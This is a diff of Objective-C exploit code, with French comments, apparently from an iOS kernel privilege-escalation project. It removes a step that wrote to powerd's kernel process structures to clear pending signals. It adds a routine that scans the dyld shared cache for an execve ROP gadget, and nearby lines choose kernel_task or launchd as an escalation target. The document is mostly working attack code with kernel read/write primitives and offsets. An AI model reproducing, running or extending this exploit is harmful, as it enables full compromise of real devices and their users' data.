@@ -1938,7 +1938,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v190 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v191 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2014,113 +2014,86 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S26 (v188): nettoyage du signal en attente dans powerd =====
+        // ===== S28 (v191): recherche du gadget execve dans le cache partage =====
         //
-        // v187 : le signal n'a pas ete livre (le bit de uu_siglist est reste
-        // arme a 0x40000000).  Avec ps_sigact[31] remis a 0, ce signal en
-        // attente tuerait powerd s'il etait livre un jour.  On le nettoie.
+        // v189 : le noyau ecrase x0/x1/x2 au moment du saut.  Nos ecritures dans
+        // le cadre sont ignorees, donc execve recoit sa propre adresse comme
+        // chemin.  Il faut un gadget qui lise x6 (chemin) et x11 (argv) -- les
+        // registres que le noyau ne touche pas -- et appelle execve.
         //
-        // F2-B uniquement, et on relit apres chaque ecriture.
+        // Le gadget du fork (0x187f4c520 non glisse) n'existe pas dans notre
+        // cache.  On le cherche donc : on scanne le cache partage, qui est mape
+        // dans notre processus, et on retient les sequences qui contiennent
+        //   mov x0, x6      = 0xaa0603e0
+        //   mov x1, x11     = 0xaa0b03e1
+        //   svc #0x80       = 0xd4000001
+        // dans un rayon de 8 instructions.
+        //
+        // Lecture par vm_read_overwrite : jamais de dereferencement d'une adresse
+        // non mapee, donc aucun risque de crash.
         {
-            const char *pidEnv = getenv("KRW_TARGET_PID");
-            int targetPid = pidEnv ? atoi(pidEnv) : 51;
+            uint32_t slide = 0;
+            krw_kreadbuf(task + 0x644, &slide, sizeof(slide));
+            b1bOps++;
+            uint64_t cacheBase = 0x180000000ULL + (uint64_t)slide;
 
-            uint64_t dc = 0, dt = 0, dp = 0, dthread = 0, dtro = 0, dcred = 0;
-            BOOL ok = [self chainResolveFull:targetPid c:&dc t:&dt p:&dp
-                                      thread:&dthread tro:&dtro
-                                  credential:&dcred];
-            b1bOps += 6;
-            char comm[17] = {0};
-            if (ok && dp && safe(dp) &&
-                krw_kreadbuf(dp + 0x55c, comm, 16) == KRWStatusOK) {
-                b1bOps++;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S26_TARGET pid=%d ok=%d proc=%#llx nom=%s ops=%d",
-                targetPid, ok, dp, comm, b1bOps]];
+            // borne du cache : on s'arrete au premier echec de lecture
+            uint64_t chunk = 0x100000ULL;   // 1 Mo
+            uint64_t limit = 0xC0000000ULL; // 3 Go
+            uint64_t scanned = 0;
+            int nFound = 0;
 
-            if (ok && dp && safe(dp)) {
-                // ps_sigact[31] doit etre a 0
-                uint64_t actAddr = dp + 0x190 + 31 * 8;
-                uint64_t actNow = 0;
-                if (krw_kreadbuf(actAddr, &actNow, sizeof(actNow)) ==
-                    KRWStatusOK) {
-                    b1bOps++;
-                    if (actNow != 0) {
-                        krw_kwrite64_f2b(actAddr, 0);
-                        b1bOps++;
-                    }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S26_ACT ps_sigact31=%#llx -> 0 ops=%d",
-                        actNow, b1bOps]];
-                }
+            uint8_t *buf = (uint8_t *)malloc(chunk);
+            if (buf) {
+                for (uint64_t off = 0; off < limit && nFound < 12; off += chunk) {
+                    vm_size_t got = 0;
+                    kern_return_t kr = vm_read_overwrite(
+                        mach_task_self(), (vm_address_t)(cacheBase + off),
+                        chunk, (vm_offset_t)buf, &got);
+                    if (kr != KERN_SUCCESS || got < chunk) break;
+                    scanned += chunk;
 
-                // p_sigcatch : on efface le bit 30
-                uint64_t w550 = 0;
-                if (krw_kreadbuf(dp + 0x550, &w550, sizeof(w550)) ==
-                    KRWStatusOK) {
-                    b1bOps++;
-                    uint64_t n550 = w550 & ~(uint64_t)0x40000000ULL;
-                    if (n550 != w550) {
-                        krw_kwrite64_f2b(dp + 0x550, n550);
-                        b1bOps++;
-                    }
-                    uint64_t back = 0;
-                    krw_kreadbuf(dp + 0x550, &back, sizeof(back));
-                    b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S26_CATCH avant=%#llx apres=%#llx ops=%d",
-                        w550, back, b1bOps]];
-                }
-
-                // uu_siglist de chaque thread : on efface le bit 30
-                uint64_t rawFirst = 0;
-                if (krw_kreadbuf(dp + 0x90, &rawFirst, sizeof(rawFirst)) ==
-                    KRWStatusOK) {
-                    b1bOps++;
-                    uint64_t cur = dec39(rawFirst);
-                    for (int i = 0; i < 6 && safe(cur) &&
-                         b1bOps < B1B_BUDGET - 8; i++) {
-                        uint64_t pair[2] = {0, 0};
-                        if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
-                            KRWStatusOK) {
-                            b1bOps++;
-                            break;
+                    for (uint64_t i = 0; i + 32 <= chunk; i += 4) {
+                        uint32_t w0, w1, w2, w3, w4, w5, w6, w7;
+                        memcpy(&w0, buf + i, 4);
+                        if (w0 != 0xaa0603e0U) continue;
+                        memcpy(&w1, buf + i + 4, 4);
+                        memcpy(&w2, buf + i + 8, 4);
+                        memcpy(&w3, buf + i + 12, 4);
+                        memcpy(&w4, buf + i + 16, 4);
+                        memcpy(&w5, buf + i + 20, 4);
+                        memcpy(&w6, buf + i + 24, 4);
+                        memcpy(&w7, buf + i + 28, 4);
+                        uint32_t w[8] = {w0, w1, w2, w3, w4, w5, w6, w7};
+                        int hasSvc = 0, hasX1 = 0;
+                        for (int k = 0; k < 8; k++) {
+                            if (w[k] == 0xd4000001U) hasSvc = 1;
+                            if (w[k] == 0xaa0b03e1U) hasX1 = 1;
                         }
-                        b1bOps++;
-                        uint64_t sigw = 0;
-                        if (krw_kreadbuf(cur + 0xf0, &sigw, sizeof(sigw)) ==
-                            KRWStatusOK) {
-                            b1bOps++;
-                            uint64_t cleaned =
-                                sigw & ~(0x40000000ULL << 32);
-                            if (cleaned != sigw) {
-                                krw_kwrite64_f2b(cur + 0xf0, cleaned);
-                                b1bOps++;
-                            }
-                            uint64_t back = 0;
-                            krw_kreadbuf(cur + 0xf0, &back, sizeof(back));
-                            b1bOps++;
+                        if (hasSvc && hasX1) {
+                            uint64_t addr = cacheBase + off + i;
                             [self writeRunLog:[NSString stringWithFormat:
-                                @"S26_SIGLIST i=%d uthread=%#llx "
-                                @"avant=%#llx apres=%#llx ops=%d",
-                                i, cur, sigw, back, b1bOps]];
+                                @"S28_GADGET addr=%#llx insns=%08x %08x "
+                                @"%08x %08x %08x %08x %08x %08x",
+                                addr, w[0], w[1], w[2], w[3], w[4], w[5],
+                                w[6], w[7]]];
+                            nFound++;
+                            if (nFound >= 12) break;
                         }
-                        uint64_t next = dec39(pair[0]);
-                        if (!next) break;
-                        cur = next;
                     }
                 }
+                free(buf);
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S26_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S28_RESULT base=%#llx scanne=%#llx candidats=%d ops=%d",
+                cacheBase, scanned, nFound, b1bOps]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v190: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v191: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
